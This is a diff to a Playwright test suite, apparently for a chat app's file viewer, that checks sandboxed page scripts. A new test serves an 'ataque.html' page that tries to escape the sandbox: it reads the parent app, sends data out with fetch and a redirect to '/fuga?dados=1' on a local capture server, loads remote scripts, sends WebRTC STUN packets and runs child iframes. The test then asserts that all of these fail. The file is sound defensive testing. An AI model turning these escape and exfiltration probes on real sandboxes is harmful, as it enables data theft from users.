@@ -1,4 +1,7 @@
 import { createHash } from 'node:crypto'
+import { createSocket } from 'node:dgram'
+import { createServer } from 'node:http'
+import type { AddressInfo } from 'node:net'
 import { expect, openSeededSession, test } from './fixtures'
 
 const png = Buffer.from('iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAQAAAC1HAwCAAAAC0lEQVR42mP8/x8AAwMCAO+aWQ0AAAAASUVORK5CYII=', 'base64')
@@ -215,38 +218,87 @@ test.describe('leitor de arquivos da conversa', () => {
     await expect((await openFile(page, context, 'sumiu.py')).getByRole('alert')).toContainText('Não há nenhum arquivo')
   })
 
-  test('roda os scripts da página só com o clique, sem rede e sem sair do lugar', async ({ page, context }) => {
-    const html = `<!doctype html><h1>Parado</h1><script src="app.js"></script><script>
-      localStorage.setItem('voto', '1')
-      const out = document.createElement('p')
-      document.body.append(out)
-      const log = (text) => { out.textContent += text + ';' }
-      log('voto ' + localStorage.getItem('voto'))
-      try { parent.document.title; log('leu o app') } catch { log('app isolado') }
-      fetch(location.origin === 'null' ? 'http://127.0.0.1:' + PORTA + '/api/health' : '/').then(() => log('rede'), () => log('sem rede'))
-    </script>`
-    const port = new URL(test.info().project.use.baseURL ?? 'http://127.0.0.1').port
+  test('roda os scripts da página só com o clique', async ({ page, context }) => {
     await serve(context, {
-      [`${root}/index.html`]: html.replace('PORTA', port),
-      [`${root}/app.js`]: 'document.querySelector("h1").textContent = "Rodando"',
-      [`${root}/fuga.html`]: `<!doctype html><p>Fica</p><script>location.href = 'http://127.0.0.1:${port}/fuga?dados=1'</script>`,
+      [`${root}/index.html`]: `<!doctype html><head><script defer src="depois.js"></script><script>
+          document.addEventListener('DOMContentLoaded', () => log('pronta'))
+          window.addEventListener('load', () => log('carregada'))
+        </script></head>
+        <h1>Parado</h1><p></p><button onclick="log('clique ' + this.textContent)">fixo</button><div id="lista"></div>
+        <script src="app.js"></script><script>
+          localStorage.setItem('voto', '1')
+          log('voto ' + localStorage.getItem('voto'))
+          document.querySelector('#lista').innerHTML = '<button onclick="log(\\'clique \\' + this.textContent)">criado</button>'
+        </script><script type="module">log('modulo')</script>`,
+      [`${root}/app.js`]: 'function log(text) { document.querySelector("p").textContent += text + ";" }\ndocument.querySelector("h1").textContent = "Rodando"',
+      [`${root}/depois.js`]: 'log("defer")',
     })
-    const left: string[] = []
-    context.on('request', (request) => { if (request.url().includes('/fuga?')) left.push(request.url()) })
     const reader = await openFile(page, context, `${root}/index.html`)
     const frame = reader.locator('iframe').contentFrame()
     await expect(frame.getByRole('heading')).toHaveText('Parado')
     await reader.getByRole('button', { name: 'Rodar scripts' }).click()
     await expect(frame.getByRole('heading')).toHaveText('Rodando')
-    await expect(frame.locator('p')).toHaveText('voto 1;app isolado;sem rede;')
+    await expect(frame.locator('p')).toHaveText('voto 1;defer;modulo;pronta;carregada;')
+    await frame.getByRole('button', { name: 'fixo' }).click()
+    await frame.getByRole('button', { name: 'criado' }).click()
+    await expect(frame.locator('p')).toHaveText('voto 1;defer;modulo;pronta;carregada;clique fixo;clique criado;')
     await reader.getByRole('button', { name: 'Parar scripts' }).click()
     await expect(frame.getByRole('heading')).toHaveText('Parado')
+  })
+
+  test('os scripts da página não alcançam a rede nem o app', async ({ page, context }) => {
+    // The outside world: anything that arrives here has left the page.
+    const left: string[] = []
+    const site = createServer((request, response) => { left.push(request.url!); response.setHeader('Access-Control-Allow-Origin', '*').end('1') })
+    await new Promise<void>((ready) => site.listen(0, '127.0.0.1', ready))
+    const { port } = site.address() as AddressInfo
+    // WebRTC is out of the reach of the CSP: a STUN request would arrive here.
+    const listener = createSocket('udp4')
+    const packets: Buffer[] = []
+    listener.on('message', (message) => packets.push(message))
+    await new Promise<void>((ready) => listener.bind(0, '127.0.0.1', ready))
+    const stun = `const pc = new RTCPeerConnection({ iceServers: [{ urls: 'stun:127.0.0.1:${listener.address().port}' }] })
+      pc.createDataChannel('x'); pc.createOffer().then((offer) => pc.setLocalDescription(offer))`
+    await serve(context, {
+      [`${root}/ataque.html`]: `<!doctype html><p></p><script>
+        const log = (text) => { document.querySelector('p').textContent += text + ';' }
+        onmessage = (event) => log(event.data)
+        try { parent.document.title; log('leu o app') } catch { log('app isolado') }
+        fetch('http://127.0.0.1:${port}/fuga?fetch').then(() => log('rede'), () => log('sem rede'))
+        try { ${stun}; log('webrtc') } catch { log('sem webrtc') }
+        log(document.querySelector('[nonce], meta') ? 'viu a chave' : 'sem chave')
+        const remote = document.createElement('script')
+        remote.src = 'http://127.0.0.1:${port}/fuga?script'
+        remote.onload = () => log('script da rede')
+        remote.onerror = () => log('sem script da rede')
+        document.body.append(remote)
+        const child = document.createElement('iframe')
+        child.srcdoc = '<script>parent.postMessage("filho rodou", "*");' + ${JSON.stringify(stun)} + '<' + '/script><img src=x onerror="parent.postMessage(\\'filho rodou\\', \\'*\\')">'
+        document.body.append(child)
+        const blank = document.createElement('iframe')
+        document.body.append(blank)
+        try { new blank.contentWindow.RTCPeerConnection(); log('webrtc no filho') } catch { log('filho isolado') }
+        const link = document.createElement('iframe')
+        link.src = 'javascript:parent.postMessage("filho rodou", "*")'
+        document.body.append(link)
+        setTimeout(() => log('fim'), 1500)
+      </script>`,
+      [`${root}/fuga.html`]: `<!doctype html><p>Fica</p><script>location.href = 'http://127.0.0.1:${port}/fuga?dados=1'</script>`,
+    })
+    const reader = await openFile(page, context, `${root}/ataque.html`)
+    await reader.getByRole('button', { name: 'Rodar scripts' }).click()
+    const result = reader.locator('iframe').contentFrame().locator('p')
+    await expect(result).toContainText('fim;')
+    expect((await result.textContent())!.split(';').sort()).toEqual(['', 'app isolado', 'filho isolado', 'fim', 'sem chave', 'sem rede', 'sem script da rede', 'sem webrtc'])
 
     const escaping = await openFile(page, context, `${root}/fuga.html`)
     await escaping.getByRole('button', { name: 'Rodar scripts' }).click()
     await expect(escaping.getByRole('button', { name: 'Parar scripts' })).toBeVisible()
     await escaping.waitForTimeout(500)
     expect(left).toEqual([])
+    expect(packets).toHaveLength(0)
+    listener.close()
+    site.close()
   })
 
   test('toca áudio e mostra PDF no próprio leitor', async ({ page, context }) => {
